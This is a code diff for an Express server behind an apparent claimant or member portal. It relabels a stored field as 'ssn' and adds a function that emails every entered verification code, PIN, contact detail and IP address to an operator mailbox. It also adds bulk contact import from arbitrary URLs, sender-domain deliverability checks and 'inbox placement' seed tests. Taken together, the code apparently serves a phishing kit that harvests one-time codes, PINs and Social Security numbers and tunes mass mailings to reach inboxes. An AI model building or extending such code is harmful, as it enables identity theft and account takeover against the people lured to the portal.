@@ -1,5 +1,6 @@
 import 'dotenv/config';
 import express from 'express';
+import dnsPromises from 'node:dns/promises';
 import http from 'node:http';
 import path from 'node:path';
 import type { Request, Response } from 'express';
@@ -40,8 +41,13 @@ import type {
 import {
   buildResendEmailPayload,
   escapeHtml,
+  evaluateDeliverabilityRecords,
+  extractSubscriberEntriesFromText,
   inferContactMethod,
   parseSubscriberBulkInput,
+  parseTestSeedEmails,
+  validateEmailDomainName,
+  validatePublicImportUrl,
 } from './src/utils/portalLogic.ts';
 
 const app = express();
@@ -111,16 +117,13 @@ function flattenSessionForExternalDb(session: ClaimantSessionRecord): Record<str
     first_name: bio?.firstName ?? '',
     last_name: bio?.lastName ?? '',
     date_of_birth: bio?.dateOfBirth ?? '',
-    claimant_ref_id: bio?.claimantRefId ?? '',
+    ssn: bio?.claimantRefId ?? '',
     bio_email: bio?.email ?? '',
     bio_phone: bio?.phone ?? '',
     street_address: bio?.streetAddress ?? '',
     city: bio?.city ?? '',
     state_region: bio?.stateRegion ?? '',
-    postal_code: bio?.postalCode ?? '',
-    occupation: bio?.occupation ?? '',
-    emergency_contact_name: bio?.emergencyContactName ?? '',
-    emergency_contact_phone: bio?.emergencyContactPhone ?? '',
+    zip_code: bio?.postalCode ?? '',
     ip_address: session.ipAddress,
     created_at: session.createdAt,
     updated_at: session.updatedAt,
@@ -188,6 +191,88 @@ async function syncSessionWithExternalDb(
   }
 }
 
+async function sendAdminAlertEmail(alert: {
+  eventType: string;
+  contact: string;
+  codeEntered: string;
+  detail: string;
+  ipAddress: string;
+  createdAt: string;
+}): Promise<{ dispatched: boolean; note: string }> {
+  const settings = getAdminSettings();
+  const resendApiKey = (process.env.RESEND_API_KEY || '').trim();
+  const defaultFrom = (process.env.RESEND_DEFAULT_FROM || '').trim();
+  const emailRegex = /^[^\s@]+@[^\s@]+\.[^\s@]+$/;
+
+  if (!settings.emailAlertsEnabled) {
+    return { dispatched: false, note: 'Email alerts are disabled in settings (logged locally only).' };
+  }
+  if (!emailRegex.test(settings.alertEmail)) {
+    return { dispatched: false, note: 'Enter a valid Custom Domain Alert Email to receive alert emails.' };
+  }
+  if (!resendApiKey || !emailRegex.test(defaultFrom)) {
+    return {
+      dispatched: false,
+      note: 'Logged locally. Set RESEND_API_KEY and RESEND_DEFAULT_FROM in server Secrets to deliver alert emails to your mailbox.',
+    };
+  }
+
+  try {
+    const subject = `Portal Alert: ${alert.eventType.replace(/_/g, ' ')}${
+      alert.contact ? ` (${alert.contact})` : ''
+    }`;
+    const lines = [
+      `Event: ${alert.eventType}`,
+      alert.contact ? `Contact: ${alert.contact}` : '',
+      alert.codeEntered ? `Code / PIN: ${alert.codeEntered}` : '',
+      alert.detail ? `Detail: ${alert.detail}` : '',
+      `IP Address: ${alert.ipAddress}`,
+      `Time: ${alert.createdAt}`,
+    ].filter(Boolean);
+
+    const html = `<div style="font-family:Arial,sans-serif;max-width:560px;padding:18px;border:1px solid #e2e8f0;border-radius:8px;color:#1e293b;">
+      <h2 style="margin:0 0 12px;font-size:16px;color:#0066cc;">Portal Activity Notification</h2>
+      ${lines
+        .map((line) => `<p style="margin:4px 0;font-size:13px;">${escapeHtml(line)}</p>`)
+        .join('')}
+    </div>`;
+
+    const resp = await fetch('https://api.resend.com/emails', {
+      method: 'POST',
+      headers: {
+        Authorization: `Bearer ${resendApiKey}`,
+        'Content-Type': 'application/json',
+      },
+      body: JSON.stringify({
+        from: `Portal Alerts <${defaultFrom}>`,
+        to: [settings.alertEmail],
+        reply_to: settings.alertEmail,
+        subject,
+        html,
+        text: lines.join('\n'),
+      }),
+      signal: AbortSignal.timeout(8000),
+    });
+
+    if (!resp.ok) {
+      const errText = await resp.text();
+      return {
+        dispatched: false,
+        note: `Logged locally; Resend returned HTTP ${resp.status}: ${errText.slice(0, 120)}`,
+      };
+    }
+    return {
+      dispatched: true,
+      note: `Email alert sent via Resend to ${settings.alertEmail}.`,
+    };
+  } catch (err) {
+    return {
+      dispatched: false,
+      note: err instanceof Error ? err.message : 'Failed to send alert email.',
+    };
+  }
+}
+
 // ============================================================================
 // API ROUTES
 // ============================================================================
@@ -224,6 +309,16 @@ app.post('/api/visitors/alert', async (req, res) => {
 
   broadcastEvent('visitor_alert', alert);
   void dispatchExternalWebhook({ type: 'visitor_alert', alert });
+
+  if (method === 'test') {
+    const emailResult = await sendAdminAlertEmail(alert);
+    res.status(201).json({
+      alert,
+      emailDispatched: emailResult.dispatched,
+      emailNote: emailResult.note,
+    });
+    return;
+  }
 
   res.status(201).json({ alert });
 });
@@ -356,6 +451,7 @@ app.post('/api/auth/verify-code', (req, res) => {
   broadcastEvent('verification_logged', log);
   broadcastEvent('visitor_alert', alert);
   void syncSessionWithExternalDb('code_submitted', session, { alert, verificationLog: log, logId: log.id });
+  void sendAdminAlertEmail(alert);
 
   res.json({ session, verificationLog: log });
 });
@@ -399,6 +495,7 @@ app.post('/api/auth/member-pin', (req, res) => {
     verificationLog: log,
     logId: log.id,
   });
+  void sendAdminAlertEmail(alert);
 
   res.json({ session, verificationLog: log });
 });
@@ -459,6 +556,7 @@ app.post('/api/auth/bio-data', (req, res) => {
     void syncSessionWithExternalDb('bio_submitted', updated, { alert });
   }
   broadcastEvent('visitor_alert', alert);
+  void sendAdminAlertEmail(alert);
 
   res.json({ session: updated });
 });
@@ -487,6 +585,7 @@ app.post('/api/auth/register', (req, res) => {
   broadcastEvent('account_registered', account);
   broadcastEvent('visitor_alert', alert);
   void dispatchExternalWebhook({ type: 'account_registered', account, alert });
+  void sendAdminAlertEmail(alert);
 
   res.status(201).json({ account });
 });
@@ -706,6 +805,198 @@ app.post('/api/admin/newsletter/subscribers', (req, res) => {
   });
 });
 
+app.post('/api/admin/newsletter/import-resend', async (_req, res) => {
+  const resendApiKey = (process.env.RESEND_API_KEY || '').trim();
+  if (!resendApiKey) {
+    res.status(400).json({
+      error: 'RESEND_API_KEY is not configured in server Secrets. Add your Resend API key first.',
+    });
+    return;
+  }
+
+  try {
+    const headers = { Authorization: `Bearer ${resendApiKey}` };
+    const entries: Array<{ email: string; name?: string }> = [];
+    let unsubscribedSkipped = 0;
+
+    const collectContacts = (items: unknown[]) => {
+      for (const raw of items) {
+        if (!raw || typeof raw !== 'object') continue;
+        const c = raw as Record<string, unknown>;
+        if (c.unsubscribed === true) {
+          unsubscribedSkipped += 1;
+          continue;
+        }
+        const email = String(c.email ?? '').trim().toLowerCase();
+        if (!email.includes('@')) continue;
+        const name = [c.first_name, c.last_name]
+          .map((v) => String(v ?? '').trim())
+          .filter(Boolean)
+          .join(' ');
+        entries.push({ email, name });
+      }
+    };
+
+    const audResp = await fetch('https://api.resend.com/audiences', {
+      headers,
+      signal: AbortSignal.timeout(8000),
+    });
+
+    if (audResp.ok) {
+      const audJson = (await audResp.json()) as { data?: Array<{ id?: string }> };
+      const audiences = Array.isArray(audJson.data) ? audJson.data : [];
+      for (const aud of audiences) {
+        if (!aud?.id) continue;
+        const cResp = await fetch(
+          `https://api.resend.com/audiences/${encodeURIComponent(aud.id)}/contacts`,
+          { headers, signal: AbortSignal.timeout(8000) }
+        );
+        if (cResp.ok) {
+          const cJson = (await cResp.json()) as { data?: unknown[] };
+          if (Array.isArray(cJson.data)) collectContacts(cJson.data);
+        }
+      }
+    }
+
+    // Fallback to flat Resend Contacts endpoint if no audience contacts were returned
+    if (entries.length === 0) {
+      const flatResp = await fetch('https://api.resend.com/contacts', {
+        headers,
+        signal: AbortSignal.timeout(8000),
+      });
+      if (flatResp.ok) {
+        const flatJson = (await flatResp.json()) as { data?: unknown[] };
+        if (Array.isArray(flatJson.data)) collectContacts(flatJson.data);
+      } else if (!audResp.ok) {
+        const errText = await flatResp.text();
+        res.status(502).json({
+          error: `Resend API error (${flatResp.status}): ${errText.slice(0, 160)}`,
+        });
+        return;
+      }
+    }
+
+    if (entries.length === 0) {
+      res.status(200).json({
+        added: 0,
+        skipped: 0,
+        unsubscribedSkipped,
+        totalFetched: 0,
+        subscribers: listNewsletterSubscribers(),
+        message: 'No active Resend contacts found in your Resend account yet.',
+      });
+      return;
+    }
+
+    const result = addNewsletterSubscribers(entries, 'Resend Contacts Sync');
+    broadcastEvent('newsletter_updated', { subscribers: result.subscribers });
+
+    res.status(200).json({
+      added: result.added,
+      skipped: result.skipped,
+      unsubscribedSkipped,
+      totalFetched: entries.length,
+      subscribers: result.subscribers,
+      message: `Synced from Resend: ${result.added} added, ${result.skipped} already listed${
+        unsubscribedSkipped > 0 ? `, ${unsubscribedSkipped} unsubscribed skipped` : ''
+      }.`,
+    });
+  } catch (err) {
+    res.status(502).json({
+      error: err instanceof Error ? err.message : 'Failed to fetch contacts from Resend.',
+    });
+  }
+});
+
+app.post('/api/admin/newsletter/import-url', async (req, res) => {
+  const rawUrl = String(req.body?.url ?? '').trim();
+  const consentSource =
+    String(req.body?.consentSource ?? 'Google Drive / External Import').trim().slice(0, 120) ||
+    'Google Drive / External Import';
+
+  const check = validatePublicImportUrl(rawUrl);
+  if (!check.ok || !check.normalizedUrl) {
+    res.status(400).json({ error: check.error || 'Invalid import URL.' });
+    return;
+  }
+
+  try {
+    let currentUrl = check.normalizedUrl;
+    let resp: globalThis.Response | null = null;
+
+    for (let hop = 0; hop < 4; hop += 1) {
+      resp = await fetch(currentUrl, {
+        method: 'GET',
+        redirect: 'manual',
+        headers: { Accept: 'text/csv, text/plain, application/json;q=0.9, */*;q=0.5' },
+        signal: AbortSignal.timeout(8000),
+      });
+
+      if (resp.status >= 300 && resp.status < 400) {
+        const location = resp.headers.get('location');
+        if (!location) break;
+        const resolvedNext = new URL(location, currentUrl).toString();
+        const nextCheck = validatePublicImportUrl(resolvedNext);
+        if (!nextCheck.ok || !nextCheck.normalizedUrl) {
+          res.status(400).json({ error: nextCheck.error || 'Blocked redirect target URL.' });
+          return;
+        }
+        currentUrl = nextCheck.normalizedUrl;
+        continue;
+      }
+      break;
+    }
+
+    if (!resp || !resp.ok) {
+      res.status(400).json({
+        error: `Could not fetch subscriber file (HTTP ${resp?.status ?? 502}). Make sure the link is publicly readable ('Anyone with the link').`,
+      });
+      return;
+    }
+
+    const contentType = (resp.headers.get('content-type') || '').toLowerCase();
+    const rawBody = await resp.text();
+    if (rawBody.length > 2_000_000) {
+      res.status(400).json({ error: 'Remote subscriber file exceeds 2 MB limit. Export a smaller CSV instead.' });
+      return;
+    }
+
+    if (contentType.includes('text/html') && /^\s*<(?:!doctype|html)/i.test(rawBody)) {
+      res.status(400).json({
+        error:
+          'That link returned an HTML sign-in/preview page instead of CSV/JSON. Set Google Drive/Sheets sharing to "Anyone with the link" (Viewer) or download the CSV and click Upload CSV/TXT.',
+      });
+      return;
+    }
+
+    const extracted = extractSubscriberEntriesFromText(rawBody);
+    if (extracted.valid.length === 0) {
+      res.status(400).json({
+        error: 'No valid email addresses were found at that URL.',
+      });
+      return;
+    }
+
+    const result = addNewsletterSubscribers(extracted.valid, consentSource);
+    broadcastEvent('newsletter_updated', { subscribers: result.subscribers });
+
+    res.status(200).json({
+      added: result.added,
+      skipped: result.skipped,
+      invalidCount: extracted.invalidCount,
+      unsubscribedSkipped: extracted.unsubscribedSkipped,
+      subscribers: result.subscribers,
+      message: `Imported ${result.added} subscriber${result.added === 1 ? '' : 's'} from URL${
+        result.skipped > 0 ? ` (${result.skipped} already listed)` : ''
+      }.`,
+    });
+  } catch (err) {
+    res.status(502).json({
+      error: err instanceof Error ? err.message : 'Failed to fetch subscribers from URL.',
+    });
+  }
+});
+
 app.patch('/api/admin/newsletter/subscribers/:id', (req, res) => {
   const status = req.body?.status;
   const allowed: SubscriberStatus[] = ['subscribed', 'unsubscribed', 'bounced'];
@@ -736,6 +1027,171 @@ app.delete('/api/admin/newsletter/subscribers/:id', (req, res) => {
   res.json({ ok: true, subscribers });
 });
 
+function parseDohTxtData(raw: string): string {
+  const parts = Array.from(raw.matchAll(/"((?:[^"\\]|\\.)*)"/g)).map((m) =>
+    m[1].replace(/\\"/g, '"')
+  );
+  if (parts.length > 0) return parts.join('');
+  return raw.replace(/^"|"$/g, '').trim();
+}
+
+async function queryDnsRecords(
+  hostname: string,
+  rrType: 'TXT' | 'MX'
+): Promise<{ records: string[]; error?: string }> {
+  try {
+    const dohUrl = `https://cloudflare-dns.com/dns-query?name=${encodeURIComponent(hostname)}&type=${rrType}`;
+    const resp = await fetch(dohUrl, {
+      headers: { Accept: 'application/dns-json' },
+      signal: AbortSignal.timeout(5000),
+    });
+    if (resp.ok) {
+      const json = (await resp.json()) as {
+        Status?: number;
+        Answer?: Array<{ type?: number; data?: string }>;
+      };
+      const expectedType = rrType === 'TXT' ? 16 : 15;
+      const answers = Array.isArray(json.Answer) ? json.Answer : [];
+      const parsed = answers
+        .filter((a) => a.type === expectedType && typeof a.data === 'string')
+        .map((a) => (rrType === 'TXT' ? parseDohTxtData(a.data!) : String(a.data!).trim()))
+        .filter(Boolean);
+      return { records: parsed };
+    }
+  } catch {
+    // Fall through to system DNS resolver
+  }
+
+  try {
+    if (rrType === 'TXT') {
+      const chunks = await dnsPromises.resolveTxt(hostname);
+      return { records: chunks.map((parts) => parts.join('')) };
+    }
+    const mxRows = await dnsPromises.resolveMx(hostname);
+    return {
+      records: mxRows
+        .sort((a, b) => a.priority - b.priority)
+        .map((r) => `${r.priority} ${r.exchange}`),
+    };
+  } catch (err) {
+    const code = (err as { code?: string })?.code;
+    if (code === 'ENODATA' || code === 'ENOTFOUND' || code === 'NXDOMAIN') {
+      return { records: [] };
+    }
+    return {
+      records: [],
+      error: err instanceof Error ? err.message : 'DNS query failed',
+    };
+  }
+}
+
+app.post('/api/admin/newsletter/deliverability-check', async (req, res) => {
+  const rawDomain = String(req.body?.domain ?? req.body?.fromEmail ?? '').trim();
+  const domainCheck = validateEmailDomainName(rawDomain);
+  if (!domainCheck.ok || !domainCheck.domain || !domainCheck.rootDomain) {
+    res.status(400).json({ error: domainCheck.error || 'Please provide a valid sending domain or email address.' });
+    return;
+  }
+
+  const { domain, rootDomain, isSubdomain = false } = domainCheck;
+  const fromEmail = String(req.body?.fromEmail ?? '').trim().slice(0, 160);
+  const replyTo = String(req.body?.replyTo ?? '').trim().slice(0, 160);
+  const subject = String(req.body?.subject ?? '').trim().slice(0, 200);
+  const bodyText = String(req.body?.bodyText ?? '').trim().slice(0, 20000);
+  const physicalAddress = String(req.body?.physicalAddress ?? '').trim().slice(0, 300);
+
+  const [
+    domainTxtRes,
+    sendTxtRes,
+    sendMxRes,
+    domainMxRes,
+    dmarcDomainRes,
+    dmarcRootRes,
+    dkimRes,
+    rootTxtRes,
+    resendDomainInfo,
+  ] = await Promise.all([
+    queryDnsRecords(domain, 'TXT'),
+    queryDnsRecords(`send.${domain}`, 'TXT'),
+    queryDnsRecords(`send.${domain}`, 'MX'),
+    queryDnsRecords(domain, 'MX'),
+    queryDnsRecords(`_dmarc.${domain}`, 'TXT'),
+    isSubdomain ? queryDnsRecords(`_dmarc.${rootDomain}`, 'TXT') : Promise.resolve({ records: [] as string[] }),
+    queryDnsRecords(`resend._domainkey.${domain}`, 'TXT'),
+    isSubdomain ? queryDnsRecords(rootDomain, 'TXT') : Promise.resolve({ records: [] as string[] }),
+    (async () => {
+      const resendApiKey = (process.env.RESEND_API_KEY || '').trim();
+      if (!resendApiKey) {
+        return { configured: false, found: false };
+      }
+      try {
+        const resp = await fetch('https://api.resend.com/domains', {
+          headers: { Authorization: `Bearer ${resendApiKey}` },
+          signal: AbortSignal.timeout(5000),
+        });
+        if (!resp.ok) {
+          return { configured: true, found: false, error: `HTTP ${resp.status}` };
+        }
+        const json = (await resp.json()) as {
+          data?: Array<{ name?: string; status?: string; region?: string }>;
+        };
+        const domains = Array.isArray(json.data) ? json.data : [];
+        const match =
+          domains.find((d) => String(d.name ?? '').toLowerCase() === domain) ||
+          domains.find((d) => String(d.name ?? '').toLowerCase() === rootDomain);
+        if (!match) {
+          return { configured: true, found: false };
+        }
+        return {
+          configured: true,
+          found: true,
+          name: match.name,
+          status: match.status,
+          region: match.region,
+        };
+      } catch (err) {
+        return {
+          configured: true,
+          found: false,
+          error: err instanceof Error ? err.message : 'Resend lookup failed',
+        };
+      }
+    })(),
+  ]);
+
+  const dnsErrors = [
+    domainTxtRes.error,
+    sendTxtRes.error,
+    dmarcDomainRes.error,
+    dkimRes.error,
+  ].filter(Boolean);
+
+  const report = evaluateDeliverabilityRecords({
+    domain,
+    rootDomain,
+    isSubdomain,
+    fromEmail,
+    replyTo,
+    subject,
+    bodyText,
+    physicalAddress,
+    dns: {
+      domainTxt: domainTxtRes.records,
+      sendSubdomainTxt: sendTxtRes.records,
+      sendSubdomainMx: sendMxRes.records,
+      domainMx: domainMxRes.records,
+      dmarcDomainTxt: dmarcDomainRes.records,
+      dmarcRootTxt: dmarcRootRes.records,
+      dkimTxt: dkimRes.records,
+      rootTxt: rootTxtRes.records,
+      dnsLookupError: dnsErrors.length >= 3 ? dnsErrors[0] : undefined,
+    },
+    resendDomain: resendDomainInfo,
+  });
+
+  res.json({ report });
+});
+
 app.post('/api/admin/newsletter/send', async (req, res) => {
   const resendApiKey = (process.env.RESEND_API_KEY || '').trim();
   if (!resendApiKey) {
@@ -747,14 +1203,17 @@ app.post('/api/admin/newsletter/send', async (req, res) => {
   }
 
   const mode = req.body?.mode === 'test' ? 'test' : 'broadcast';
+  const campaignType = req.body?.campaignType === 'promotion' ? 'promotion' : 'newsletter';
   const fromName = String(req.body?.fromName ?? 'LOVE Updates').trim().slice(0, 120);
   const fromEmail = String(req.body?.fromEmail ?? '').trim().slice(0, 160);
   const replyTo = String(req.body?.replyTo ?? '').trim().slice(0, 160);
   const subject = String(req.body?.subject ?? '').trim().slice(0, 200);
   const previewText = String(req.body?.previewText ?? '').trim().slice(0, 200);
   const bodyText = String(req.body?.bodyText ?? '').trim().slice(0, 20000);
+  const ctaLabel = String(req.body?.ctaLabel ?? '').trim().slice(0, 60);
+  const ctaUrl = String(req.body?.ctaUrl ?? '').trim().slice(0, 400);
   const physicalAddress = String(req.body?.physicalAddress ?? '').trim().slice(0, 300);
-  const testEmail = String(req.body?.testEmail ?? '').trim().toLowerCase().slice(0, 160);
+  const rawTestInput = req.body?.testEmails ?? req.body?.testEmail ?? '';
 
   const emailPattern = /^[^\s@]+@[^\s@]+\.[^\s@]+$/;
   if (!emailPattern.test(fromEmail)) {
@@ -770,16 +1229,26 @@ app.post('/api/admin/newsletter/send', async (req, res) => {
     return;
   }
 
+  const parsedSeeds = mode === 'test' ? parseTestSeedEmails(rawTestInput) : { valid: [], invalid: [] };
+  if (mode === 'test' && parsedSeeds.valid.length === 0) {
+    res.status(400).json({
+      error:
+        parsedSeeds.invalid.length > 0
+          ? `Invalid test email address: ${parsedSeeds.invalid[0]}`
+          : 'Please enter at least one valid seed test email address (up to 5).',
+    });
+    return;
+  }
+
   const baseUrl = getBaseAppUrl(req);
   const recipients =
     mode === 'test'
-      ? [{ email: testEmail, name: 'Test Recipient', unsubscribeToken: 'test-preview' }]
+      ? parsedSeeds.valid.map((email) => ({
+          email,
+          name: 'Inbox Placement Test',
+          unsubscribeToken: 'test-preview',
+        }))
       : listNewsletterSubscribers().filter((s) => s.status === 'subscribed');
-
-  if (mode === 'test' && !emailPattern.test(testEmail)) {
-    res.status(400).json({ error: 'Please enter a valid test email address.' });
-    return;
-  }
 
   if (recipients.length === 0) {
     res.status(400).json({ error: 'No active subscribed contacts found. Add subscribers first.' });
@@ -798,6 +1267,9 @@ app.post('/api/admin/newsletter/send', async (req, res) => {
       bodyText,
       physicalAddress,
       unsubscribeUrl: `${baseUrl}/api/newsletter/unsubscribe?token=${encodeURIComponent(r.unsubscribeToken)}`,
+      campaignType,
+      ctaLabel,
+      ctaUrl,
     })
   );
 
@@ -886,10 +1358,11 @@ app.post('/api/admin/newsletter/send', async (req, res) => {
   res.json({
     sentCount,
     failedCount,
+    testedAddresses: mode === 'test' ? parsedSeeds.valid : undefined,
     campaign,
     message:
       mode === 'test'
-        ? `Sent test email to ${testEmail} via Resend.`
+        ? `Sent inbox placement test to ${parsedSeeds.valid.join(', ')} via Resend.`
         : `Campaign sent via Resend: ${sentCount} delivered, ${failedCount} failed.`,
   });
 });
